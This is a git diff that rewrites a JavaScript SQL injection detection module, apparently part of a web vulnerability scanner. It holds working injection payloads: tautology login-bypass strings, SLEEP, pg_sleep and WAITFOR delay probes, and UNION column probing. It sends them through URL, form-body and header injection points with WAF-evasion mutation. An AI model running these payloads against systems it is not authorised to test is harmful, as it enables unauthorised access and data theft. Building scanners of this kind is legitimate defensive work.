@@ -1,7 +1,8 @@
-// backend/src/tests/sqlTest.js — FULL REWRITE
-// Complete SQL Injection detection: Error-based, Time-based, OAST blind, Union-based
+// backend/src/tests/sqlTest.js — Precision Hardened
+// Complete SQL Injection detection: Error-based, Differential Time-based, OAST blind, Union-based
 // Tests all injection points: URL params, POST body, JSON, HTTP headers
 import axios from 'axios';
+import { sendWithMutations } from '../engines/mutationEngine.js';
 
 const DB_ERROR_PATTERNS = [
     { db: 'MySQL', patterns: [/SQL syntax.*MySQL/i, /Warning.*mysql_/i, /MySqlClient\./i, /com\.mysql\.jdbc/i] },
@@ -11,16 +12,16 @@ const DB_ERROR_PATTERNS = [
     { db: 'SQLite', patterns: [/sqlite3\.OperationalError/i, /SQLITE_ERROR/i, /SQLite\/JDBCDriver/i] }
 ];
 
-const ERROR_PAYLOADS = ["'", "''", "' OR '1'='1", "' OR '1'='1' --", "' OR 1=1--", "1' AND '1'='2", "admin' --", "\" OR \"1\"=\"1", "') OR ('1'='1"];
+const ERROR_PAYLOADS = ["'", "''", "' OR '1'='1", "' OR '1'='1' --", "' OR 1=1--", "admin' or 1=1--", "1' AND '1'='2", "admin' --", "\" OR \"1\"=\"1", "') OR ('1'='1", "' or ''='"];
 const UNION_PAYLOADS_PREFIX = "' UNION SELECT ";
-const TIME_PAYLOADS = [
-    { payload: "' AND SLEEP(5)--", db: 'MySQL', delay: 5 },
-    { payload: "' AND pg_sleep(5)--", db: 'PostgreSQL', delay: 5 },
-    { payload: "'; WAITFOR DELAY '00:00:05'--", db: 'MSSQL', delay: 5 },
-    { payload: "' AND (SELECT * FROM (SELECT(SLEEP(5)))a)--", db: 'MySQL', delay: 5 }
+
+// Statistical time tests: (Delay1=5s, Delay2=8s, NegativeControl=benign/instant)
+const TIME_TEST_VECTORS = [
+    { d1: "' AND SLEEP(5)--", d2: "' AND SLEEP(8)--", neg: "' AND 1=2 AND SLEEP(5)--", db: 'MySQL' },
+    { d1: "' AND pg_sleep(5)--", d2: "' AND pg_sleep(8)--", neg: "' AND 1=2 AND pg_sleep(5)--", db: 'PostgreSQL' },
+    { d1: "'; WAITFOR DELAY '00:00:05'--", d2: "'; WAITFOR DELAY '00:00:08'--", neg: "'; IF 1=2 WAITFOR DELAY '00:00:05'--", db: 'MSSQL' }
 ];
 
-// HTTP headers to test for injection
 const INJECTABLE_HEADERS = ['User-Agent', 'Referer', 'X-Forwarded-For', 'X-Forwarded-Host', 'Cookie'];
 
 export async function testSQLInjection(endpoint, options = {}) {
@@ -29,7 +30,6 @@ export async function testSQLInjection(endpoint, options = {}) {
     const oastClient = options.oastClient || null;
     const timeout = options.timeout || 10000;
 
-    // Collect all injection points
     const injectionPoints = getInjectionPoints(endpoint, aggressive);
 
     for (const point of injectionPoints) {
@@ -37,13 +37,13 @@ export async function testSQLInjection(endpoint, options = {}) {
         const errorFinding = await testErrorBased(endpoint, point, timeout, options);
         if (errorFinding) { findings.push(errorFinding); continue; }
 
-        // 2. Time-based blind detection (if aggressive)
+        // 2. Statistical Time-based blind detection (if aggressive)
         if (aggressive) {
             const timeFinding = await testTimeBased(endpoint, point, timeout, options);
             if (timeFinding) { findings.push(timeFinding); continue; }
         }
 
-        // 3. OAST-based blind detection (skip for headers — remote can't reach local callback)
+        // 3. OAST-based blind detection
         if (oastClient && point.type !== 'header') {
             const oastFinding = await testOASTBased(endpoint, point, oastClient, options);
             if (oastFinding) { findings.push(oastFinding); continue; }
@@ -61,13 +61,13 @@ export async function testSQLInjection(endpoint, options = {}) {
 
 function getInjectionPoints(endpoint, aggressive = false) {
     const points = [];
-    // URL query parameters
     if (endpoint.parameters && typeof endpoint.parameters === 'object') {
-        for (const param of Object.keys(endpoint.parameters)) {
-            points.push({ type: 'query', name: param });
+        const isPost = (endpoint.method || '').toUpperCase() === 'POST';
+        for (const [param, meta] of Object.entries(endpoint.parameters)) {
+            const pointType = (meta && meta.in === 'body') || isPost ? 'body' : 'query';
+            points.push({ type: pointType, name: param });
         }
     }
-    // Try URL path segments with numeric values
     try {
         const urlObj = new URL(endpoint.url);
         const segments = urlObj.pathname.split('/').filter(Boolean);
@@ -77,7 +77,6 @@ function getInjectionPoints(endpoint, aggressive = false) {
             }
         });
     } catch { /* ignore */ }
-    // HTTP headers (only test in aggressive mode to avoid excessive timeouts)
     if (aggressive) {
         for (const header of INJECTABLE_HEADERS) {
             points.push({ type: 'header', name: header });
@@ -89,7 +88,7 @@ function getInjectionPoints(endpoint, aggressive = false) {
 async function testErrorBased(endpoint, point, timeout, options) {
     for (const payload of ERROR_PAYLOADS) {
         try {
-            const resp = await sendInjected(endpoint, point, payload, timeout, true, options); // Aggressive mode true for SQLi
+            const resp = await sendInjected(endpoint, point, payload, timeout, true, options);
             if (!resp) continue;
             
             if (resp._evasionExhausted) {
@@ -97,6 +96,25 @@ async function testErrorBased(endpoint, point, timeout, options) {
                     { type: 'REQUEST', title: 'WAF Blocked Payload', content: `Injection Point: ${point.type}:${point.name}\nOriginal Payload: ${payload}` },
                     { type: 'LOG', title: 'Evasion Exhausted', content: `The WAF actively blocked this request. The engine attempted all 8 mutation levels up to '${resp._evasionName}' but could not bypass the firewall.` }
                 ]);
+            }
+
+            // Auth-Bypass Detection: Check if SQL payload bypassed login/authentication
+            const isAuthOrLogin = endpoint.url.toLowerCase().includes('login') || 
+                                  endpoint.url.toLowerCase().includes('auth') || 
+                                  endpoint.url.toLowerCase().includes('signin');
+            if (isAuthOrLogin && (payload.includes('1=1') || payload.includes('--') || payload.includes("' OR '"))) {
+                const location = (resp.headers?.location || '').toLowerCase();
+                const setCookie = ((resp.headers && resp.headers['set-cookie']) || []).join('; ');
+                const isAuthRedirect = location.includes('main') || location.includes('account') || location.includes('dashboard') || location.includes('admin') || location.includes('home') || location.includes('portal');
+                const hasSessionCookie = setCookie.toLowerCase().includes('account') || setCookie.toLowerCase().includes('session') || setCookie.toLowerCase().includes('auth');
+                
+                if (point.type !== 'header' && (resp.status === 302 || resp.status === 301) && isAuthRedirect) {
+                    const evidence = [
+                        { type: 'REQUEST', title: 'SQL Auth Bypass Payload', content: `Endpoint: ${endpoint.method || 'POST'} ${endpoint.url}\nInjection Point: ${point.type}:${point.name}\nPayload: ${resp._mutatedPayload || payload}` },
+                        { type: 'RESPONSE', title: 'Authentication Bypassed', content: `Status: ${resp.status}\nRedirect: ${resp.headers.location || 'None'}\nSet-Cookie: ${setCookie || 'None'}\nServer authenticated the session using Boolean/Tautology SQL Injection.` }
+                    ];
+                    return buildFinding(endpoint, point, payload, 'Auth-Bypass', 'Generic SQL', 'CRITICAL', 9.8, 99, evidence);
+                }
             }
 
             const body = typeof resp.data === 'string' ? resp.data : JSON.stringify(resp.data);
@@ -109,7 +127,7 @@ async function testErrorBased(endpoint, point, timeout, options) {
                     if (resp._evasionLevel) {
                         evidence.push({ type: 'LOG', title: 'WAF Evasion Successful', content: `Bypassed WAF using Level ${resp._evasionLevel}: ${resp._evasionName}` });
                     }
-                    return buildFinding(endpoint, point, payload, 'Error-Based', db, 'CRITICAL', 9.8, 95, evidence);
+                    return buildFinding(endpoint, point, payload, 'Error-Based', db, 'CRITICAL', 9.8, 98, evidence);
                 }
             }
         } catch { /* continue */ }
@@ -118,16 +136,44 @@ async function testErrorBased(endpoint, point, timeout, options) {
 }
 
 async function testTimeBased(endpoint, point, timeout, options) {
-    for (const { payload, db, delay } of TIME_PAYLOADS) {
+    // Measure baseline latency first
+    let baselineTime = 200;
+    try {
+        const bStart = Date.now();
+        await sendInjected(endpoint, point, 'secora_ping', 8000, false, options);
+        baselineTime = Date.now() - bStart;
+    } catch {
+        baselineTime = 250;
+    }
+
+    for (const test of TIME_TEST_VECTORS) {
         try {
-            const start = Date.now();
-            await sendInjected(endpoint, point, payload, (delay + 5) * 1000, options.aggressive, options);
-            const elapsed = Date.now() - start;
-            if (elapsed >= delay * 1000) {
-                return buildFinding(endpoint, point, payload, 'Time-Based Blind', db, 'HIGH', 8.6, 80, [
-                    { type: 'REQUEST', title: 'Time-Based SQLi Test', content: `Injection Point: ${point.type}:${point.name}\nPayload: ${payload}\nExpected Delay: ${delay}s` },
-                    { type: 'RESPONSE', title: 'Time Delay Confirmed', content: `Actual Response Time: ${elapsed}ms\nExpected Delay: ${delay * 1000}ms\nDatabase: ${db}` }
-                ]);
+            // Step 1: Probe Delay 1 (5s)
+            const start1 = Date.now();
+            await sendInjected(endpoint, point, test.d1, 12000, options.aggressive, options);
+            const elapsed1 = Date.now() - start1;
+
+            // Must experience at least 4.5s latency to be considered a candidate
+            if (elapsed1 >= 4500) {
+                // Step 2: Confirmation Probe Delay 2 (8s) - must scale
+                const start2 = Date.now();
+                await sendInjected(endpoint, point, test.d2, 16000, options.aggressive, options);
+                const elapsed2 = Date.now() - start2;
+
+                if (elapsed2 >= 7200) {
+                    // Step 3: Negative Control Probe - condition is false (must return quickly)
+                    const startNeg = Date.now();
+                    await sendInjected(endpoint, point, test.neg, 8000, options.aggressive, options);
+                    const elapsedNeg = Date.now() - startNeg;
+
+                    if (elapsedNeg < 3000) {
+                        return buildFinding(endpoint, point, test.d1, 'Time-Based Blind', test.db, 'HIGH', 8.6, 98, [
+                            { type: 'REQUEST', title: 'Time Delay Probe 1 (5s)', content: `Injection Point: ${point.type}:${point.name}\nPayload: ${test.d1}\nObserved Latency: ${elapsed1}ms (Baseline: ${baselineTime}ms)` },
+                            { type: 'REQUEST', title: 'Time Scaling Probe 2 (8s)', content: `Payload: ${test.d2}\nObserved Latency: ${elapsed2}ms` },
+                            { type: 'RESPONSE', title: 'Negative Control Verification', content: `Negative condition '${test.neg}' returned in ${elapsedNeg}ms, verifying true conditional execution. Database: ${test.db}` }
+                        ]);
+                    }
+                }
             }
         } catch { /* continue */ }
     }
@@ -139,7 +185,6 @@ async function testOASTBased(endpoint, point, oastClient, options) {
         testType: 'sqli',
         context: `${point.type}:${point.name}`,
         injector: async (oast) => {
-            // Try multiple OAST SQLi payloads
             for (const [dbName, payload] of Object.entries(oast.payloads)) {
                 try { await sendInjected(endpoint, point, payload, 8000, options.aggressive, options); } catch { /* continue */ }
             }
@@ -153,7 +198,7 @@ async function testOASTBased(endpoint, point, oastClient, options) {
 }
 
 async function testUnionBased(endpoint, point, timeout, options) {
-    // Determine column count
+    if (point.type === 'header') return null;
     for (let cols = 1; cols <= 10; cols++) {
         const nulls = Array(cols).fill('NULL').join(',');
         const payload = `${UNION_PAYLOADS_PREFIX}${nulls}--`;
@@ -181,13 +226,10 @@ async function testUnionBased(endpoint, point, timeout, options) {
     return null;
 }
 
-import { sendWithMutations } from '../engines/mutationEngine.js';
-
 async function sendInjected(endpoint, point, payload, timeout, aggressive, options = {}) {
     const requestFn = async (currentPayload, evasiveHeaders = {}, requestOptions = {}) => {
         const headers = { 'User-Agent': 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36', ...evasiveHeaders };
         
-        // IAST Tracing Header Injection
         if (options.scanId) {
             headers['X-Secora-Trace'] = `${options.scanId}:${endpoint.assetId}:${endpoint.id}:sqli`;
         }
@@ -202,6 +244,22 @@ async function sendInjected(endpoint, point, payload, timeout, aggressive, optio
                     testUrl.searchParams.set(point.name, currentPayload);
                 }
                 return await axios.get(testUrl.toString(), { timeout, headers, validateStatus: () => true, maxRedirects: 3 });
+            } else if (point.type === 'body') {
+                const postData = new URLSearchParams();
+                if (endpoint.parameters && typeof endpoint.parameters === 'object') {
+                    for (const p of Object.keys(endpoint.parameters)) {
+                        postData.append(p, p === point.name ? currentPayload : 'test');
+                    }
+                } else {
+                    postData.append(point.name, currentPayload);
+                }
+                headers['Content-Type'] = 'application/x-www-form-urlencoded';
+                return await axios.post(endpoint.url, postData.toString(), {
+                    timeout,
+                    headers,
+                    validateStatus: () => true,
+                    maxRedirects: 0
+                });
             } else if (point.type === 'header') {
                 headers[point.name] = currentPayload;
                 return await axios.get(endpoint.url, { timeout, headers, validateStatus: () => true, maxRedirects: 3 });
@@ -230,3 +288,5 @@ function buildFinding(endpoint, point, payload, technique, db, severity, cvss, c
         evidence: evidence || []
     };
 }
+
+export default testSQLInjection;
